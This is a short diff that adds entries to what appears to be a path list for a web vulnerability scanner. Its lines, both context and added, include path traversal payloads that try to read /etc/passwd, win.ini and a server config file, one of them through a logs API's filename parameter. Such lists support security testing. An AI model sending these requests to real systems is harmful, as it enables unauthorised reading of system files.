@@ -334,3 +334,6 @@
 /Electron/download/windows/..\..\..\Http\webroot\config.json
 /Electron/download/windows/\windows\win.ini
 /public/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e/etc/passwd
+/xmlrpc.php
+/nodes?view=summary
+/api/v0/logs/file?node_id={{nodeid}}&filename=../../../../../etc%2fpasswd&lines=50000
